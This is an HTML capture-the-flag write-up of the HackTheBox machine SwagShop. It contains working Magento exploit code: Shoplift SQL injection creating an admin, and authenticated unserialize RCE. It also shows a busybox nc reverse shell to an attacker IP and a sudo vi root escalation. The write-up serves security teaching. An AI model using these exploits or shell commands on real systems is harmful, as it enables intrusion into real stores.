@@ -1,0 +1,253 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/swagshop.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] SwagShop - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-easy">easy</span>
+                    <span class="article-cat">· linux / web</span>
+                </div>
+
+                <h1>SwagShop</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">SwagShop</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">exposed magento app/etc/local.xml</span>
+                    <span class="tag">magento shoplift sqli admin creation (supee-5344 / cve-2015-1397)</span>
+                    <span class="tag">magento ce &lt; 1.9.0.1 authenticated rce (dashboard tunnel unserialize)</span>
+                    <span class="tag">sudo vi /var/www/html/* (gtfobins)</span>
+                </div>
+
+                <img src="../../images/hackthebox/swagshop/index.png" alt="SwagShop Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+
+                <h2>Recon</h2>
+
+                <p>Starting with <code>nmap</code>. Two ports: SSH on 22 and Apache on 80.</p>
+
+                <pre><code>[SwagShop] nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- swagshop.htb
+# Nmap 7.98 scan initiated Sun Nov 29 16:38:48 2026 as: nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- swagshop.htb
+Warning: 10.129.109.81 giving up on port because retransmission cap hit (2).
+Nmap scan report for swagshop.htb (10.129.109.81)
+Host is up (0.15s latency).
+Not shown: 65384 closed tcp ports (reset), 149 filtered tcp ports (no-response)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   2048 b6:55:2b:d2:4e:8f:a3:81:72:61:37:9a:12:f6:24:ec (RSA)
+|   256 2e:30:00:7a:92:f0:89:30:59:c1:77:56:ad:51:c0:ba (ECDSA)
+|_  256 4c:50:d5:f2:70:c5:fd:c4:b2:f0:bc:42:20:32:64:34 (ED25519)
+80/tcp open  http    Apache httpd 2.4.29 ((Ubuntu))
+|_http-favicon: Unknown favicon MD5: 88733EE53676A47FC354A61C32516E82
+| http-methods:
+|_  Supported Methods: GET HEAD POST OPTIONS
+|_http-title: Home page
+|_http-server-header: Apache/2.4.29 (Ubuntu)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Sun Nov 29 16:39:34 2026 -- 1 IP address (1 host up) scanned in 46.10 seconds</code></pre>
+
+                <p>The IP answers with a redirect to <strong>swagshop.htb</strong>:</p>
+
+                <pre><code>[SwagShop] curl -i 10.129.109.81
+HTTP/1.1 302 Found
+Date: Sun, 29 Nov 2026 19:38:27 GMT
+Server: Apache/2.4.29 (Ubuntu)
+Location: http://swagshop.htb/
+Content-Length: 0
+Content-Type: text/html; charset=UTF-8</code></pre>
+
+                <p>With that name in <code>/etc/hosts</code>, the site turns out to be a <strong>Magento</strong> store. Magento 1.x has a long list of public bugs, so the first job is pinning the version. Fuzzing with a quick-hits list shows the install is wide open: config files, the release notes, <code>var/backups/</code> and more are all served directly.</p>
+
+                <pre><code>[SwagShop] ffuf -u 'http://swagshop.htb/FUZZ' -mc all -t 100 -w /usr/share/wordlists/SecLists/Discovery/Web-Content/quickhits.txt -fw 20,23
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://swagshop.htb/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/wordlists/SecLists/Discovery/Web-Content/quickhits.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 100
+ :: Matcher          : Response status: all
+ :: Filter           : Response words: 20,23
+________________________________________________
+
+app/etc/local.xml       [Status: 200, Size: 2364, Words: 642, Lines: 67, Duration: 152ms]
+app/etc/config.xml      [Status: 200, Size: 5258, Words: 2074, Lines: 154, Duration: 152ms]
+app/etc/local.xml.additional [Status: 200, Size: 9089, Words: 2303, Lines: 143, Duration: 153ms]
+app/etc/local.xml.template [Status: 200, Size: 2228, Words: 635, Lines: 67, Duration: 153ms]
+cron.sh                 [Status: 200, Size: 717, Words: 127, Lines: 29, Duration: 154ms]
+cron.php                [Status: 200, Size: 0, Words: 1, Lines: 1, Duration: 177ms]
+errors/                 [Status: 200, Size: 2149, Words: 137, Lines: 23, Duration: 152ms]
+get.php                 [Status: 404, Size: 0, Words: 1, Lines: 1, Duration: 175ms]
+install.php             [Status: 200, Size: 44, Words: 5, Lines: 4, Duration: 178ms]
+js/tiny_mce/            [Status: 200, Size: 3875, Words: 230, Lines: 31, Duration: 158ms]
+LICENSE.txt             [Status: 200, Size: 10410, Words: 1701, Lines: 48, Duration: 154ms]
+php.ini.sample          [Status: 200, Size: 886, Words: 115, Lines: 39, Duration: 152ms]
+shell/                  [Status: 200, Size: 1547, Words: 100, Lines: 20, Duration: 154ms]
+RELEASE_NOTES.txt       [Status: 200, Size: 585086, Words: 81906, Lines: 8358, Duration: 172ms]
+var/backups/            [Status: 200, Size: 755, Words: 52, Lines: 16, Duration: 152ms]
+:: Progress: [2565/2565] :: Job [1/1] :: 655 req/sec :: Duration: [0:00:08] :: Errors: 0 ::</code></pre>
+
+                <p><code>app/etc/local.xml</code> is Magento's main config file. It holds the database credentials, which are not useful from outside since MySQL is not exposed, but it also holds the <strong>install date</strong>, and that value comes back later as a secret. <code>/var/session/</code> is also browsable and full of PHP session files, but none of the sessions I tried were still valid.</p>
+
+                <p><code>RELEASE_NOTES.txt</code> tops out at <strong>1.7.0.2</strong>. That turns out to be wrong: once I had admin access the footer said <strong>Magento ver. 1.9.0.0</strong>. The release notes file is just stale, so it is a hint at best.</p>
+
+                <h2>Shoplift: unauthenticated admin creation</h2>
+
+                <p>Searching for Magento 1.x bugs led to <a href="https://blog.checkpoint.com/analyzing-magento-vulnerability/">Check Point's analysis</a> of the bug known as <strong>Shoplift</strong>, fixed by Magento's <strong>SUPEE-5344</strong> patch (the SQL injection part is CVE-2015-1397). SUPEE-5344 is the name of the security patch bundle Magento shipped in early 2015; any 1.x store that did not apply it is vulnerable, and 1.9.0.0 predates it. The bug is a chain of two problems:</p>
+
+                <ul>
+                    <li><strong>Authentication bypass.</strong> Magento's admin observer sends unauthenticated requests to the login page, except when the request carries a <code>forwarded</code> parameter. That flag is meant for internal forwards between controllers, but it is read straight from user input, so adding <code>forwarded=1</code> lets an anonymous request run an admin action. The action used is <code>Cms_Wysiwyg/directive</code>, which renders a base64 template directive passed in <code>___directive</code>.</li>
+                    <li><strong>SQL injection.</strong> The directive in the exploit decodes to <code>{{block type=Adminhtml/report_search_grid output=getCsvFile}}</code>, which builds the admin "search terms" report grid. That grid takes its filters from a base64 <code>filter</code> parameter, and the <code>popularity[field_expr]</code> value is placed into the SQL query without escaping. The MySQL adapter accepts stacked queries, so after closing the expression I can append full statements.</li>
+                </ul>
+
+                <p>The PoC I used (from <a href="https://github.com/Hackhoven/Magento-Shoplift-Exploit">Hackhoven</a>) uses those stacked statements to insert a new row into <code>admin_user</code>, with the password in Magento 1's <code>md5(salt + password):salt</code> format, and a matching row in <code>admin_role</code> that puts it in the Administrators group:</p>
+
+                <pre><code>    query_template = """
+    SET @SALT = 'rp';
+    SET @PASS = CONCAT(MD5(CONCAT( @SALT , '{password}') ), CONCAT(':', @SALT ));
+    SELECT @EXTRA := MAX(extra) FROM admin_user WHERE extra IS NOT NULL;
+    INSERT INTO `admin_user` (`firstname`, `lastname`,`email`,`username`,`password`,`created`,`lognum`,`reload_acl_flag`,`is_active`,`extra`,`rp_token`,`rp_token_created_at`) VALUES ('Firstname','Lastname','email@example.com','{username}',@PASS,NOW(),0,0,1,@EXTRA,NULL, NOW());
+    INSERT INTO `admin_role` (parent_id,tree_level,sort_order,role_type,user_id,role_name) VALUES (1,2,0,'U',(SELECT user_id FROM admin_user WHERE username = '{username}'),'Firstname');
+    """
+
+    query = query_template.replace("\n", "").format(username=username, password=password)
+    pfilter = "popularity[from]=0&amp;popularity[to]=3&amp;popularity[field_expr]=0);{0}".format(query).encode()
+
+    r = requests.post(target_url,
+                      data={"___directive": "e3tibG9jayB0eXBlPUFkbWluaHRtbC9yZXBvcnRfc2VhcmNoX2dyaWQgb3V0cHV0PWdldENzdkZpbGV9fQ",
+                            "filter": base64.b64encode(pfilter),
+                            "forwarded": 1})</code></pre>
+
+                <p>The first PoC I tried, run against the bare host, returned a <code>404</code>:</p>
+
+                <pre><code>[SwagShop] python3 magento_rce.py http://swagshop.htb ribeirin ribeirin
+&lt;!DOCTYPE HTML PUBLIC "-//IETF//DTD HTML 2.0//EN"&gt;
+&lt;html&gt;&lt;head&gt;
+&lt;title&gt;404 Not Found&lt;/title&gt;
+&lt;/head&gt;&lt;body&gt;
+&lt;h1&gt;Not Found&lt;/h1&gt;
+&lt;p&gt;The requested URL was not found on this server.&lt;/p&gt;
+&lt;hr&gt;
+&lt;address&gt;Apache/2.4.29 (Ubuntu) Server at swagshop.htb Port 80&lt;/address&gt;
+&lt;/body&gt;&lt;/html&gt;
+
+Exploit Failed</code></pre>
+
+                <p>This install does not rewrite clean URLs, so every Magento route has to go through the front controller as <code>/index.php/&lt;route&gt;</code>. Running the admin-creation script against <code>http://swagshop.htb/index.php</code> (<code>python3 magento_user_admin_creation.py http://swagshop.htb/index.php ribeirin ribeirin</code>) works: the response body is a blob of binary PNG data, followed by <code>Exploit Successful</code> and a login hint for <code>ribeirin:ribeirin</code>.</p>
+
+                <p>The admin panel is at <strong>http://swagshop.htb/index.php/admin</strong> (again, with <code>/index.php</code>), and <code>ribeirin:ribeirin</code> logs in. This is where the footer shows the real version, 1.9.0.0.</p>
+
+                <h2>Authenticated RCE as www-data</h2>
+
+                <p>With admin credentials, the next bug is the authenticated RCE for <strong>Magento CE &lt; 1.9.0.1</strong> (originally by @Ebrietas0, the <a href="https://github.com/Hackhoven/Magento-RCE">Hackhoven</a> port to Python 3). It abuses the dashboard's <code>tunnel</code> action, which proxies Google Charts images. That action takes two parameters: <code>ga</code>, a base64 blob that it passes to PHP's <code>unserialize()</code>, and <code>h</code>, an MD5 that is supposed to prove the blob came from Magento itself. The check is <code>md5(ga + secret)</code>, and the secret is the install date from <code>app/etc/local.xml</code>, the file the server hands to anyone who asks for it. So I can sign any serialized payload I want.</p>
+
+                <p>The payload is a POP chain built from classes Magento already loads. When the unserialized <code>Zend_Log</code> object is destroyed it shuts down its writers; the <code>Zend_Log_Writer_Mail</code> writer renders its layout, which is a <code>Zend_Config_Writer_Yaml</code> whose YAML encoder is set to <code>system</code> and whose config (<code>Varien_Object</code>) holds my command. The result is <code>call_user_func('system', $cmd)</code>.</p>
+
+                <p>The script logs in with mechanize, reads the <code>FORM_KEY</code> and <code>ajaxBlockUrl</code> from the dashboard, requests the orders chart block to discover the tunnel URL, then sends the signed payload. It depends on <code>mechanize</code>, which I installed in a virtualenv (<code>python3 -m venv env</code>, then <code>pip3 install mechanize</code>), and only needs the credentials and install date filled in:</p>
+
+                <pre><code>username = 'ribeirin'    # CHANGE THIS
+password = 'ribeirin'    # CHANGE THIS
+php_function = 'system'  # Note: we can only pass 1 argument to the function
+install_date = 'Wed, 08 May 2019 07:23:09 +0000'  # This needs to be the exact date from /app/etc/local.xml, you can grab with 'curl -s http://localhost:5000/app/etc/local.xml | grep date'</code></pre>
+
+                <pre><code>(env) [SwagShop] python3 magento-rce-exploit.py http://swagshop.htb/index.php/admin/ 'id'
+Form name: None
+Control name: form_key
+Control name: login[username]
+Control name: dummy
+Control name: login[password]
+Control name: None
+uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+
+                <p>Code execution as <code>www-data</code>. Swapping the command for a <code>busybox nc</code> reverse shell:</p>
+
+                <pre><code>(env) [SwagShop] python3 magento-rce-exploit.py http://swagshop.htb/index.php/admin/ 'busybox nc 10.10.14.241 35337 -e sh'
+Form name: None
+Control name: form_key
+Control name: login[username]
+Control name: dummy
+Control name: login[password]
+Control name: None
+
+[SwagShop] nc -lnvp 35337
+Listening on 0.0.0.0 35337
+Connection received on 10.129.109.81 44166
+id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+
+                <h2>Privilege Escalation</h2>
+
+                <h3>www-data to root: sudo vi</h3>
+
+                <p>The only other user with a login shell is <code>haris</code>, so I expected a pivot through him. It is not needed: <code>www-data</code> can already run <code>vi</code> as root.</p>
+
+                <pre><code>www-data@swagshop:/var/www/html$ cat /etc/passwd | grep bash
+root:x:0:0:root:/root:/bin/bash
+haris:x:1000:1000:haris,,,:/home/haris:/bin/bash
+
+www-data@swagshop:/var/www/html$ sudo -l
+Matching Defaults entries for www-data on swagshop:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User www-data may run the following commands on swagshop:
+    (root) NOPASSWD: /usr/bin/vi /var/www/html/*</code></pre>
+
+                <p>The rule is meant to let the web user edit files in the web root, but <code>vi</code> can run shell commands with <code>:!</code>, and a shell started from a root <code>vi</code> is a root shell. On top of that, the <code>*</code> in a sudoers rule matches any string, spaces included, so extra arguments after the path are allowed too. <a href="https://gtfobins.org/gtfobins/vi/">GTFOBins</a> has the one-liner: <code>-c</code> runs the <code>:!/bin/sh</code> command as soon as <code>vi</code> starts.</p>
+
+                <pre><code>www-data@swagshop:/var/www/html$ sudo vi /var/www/html/index.php -c ':!/bin/sh' /dev/null
+2 files to edit
+
+# id
+uid=0(root) gid=0(root) groups=0(root)</code></pre>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // SwagShop</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
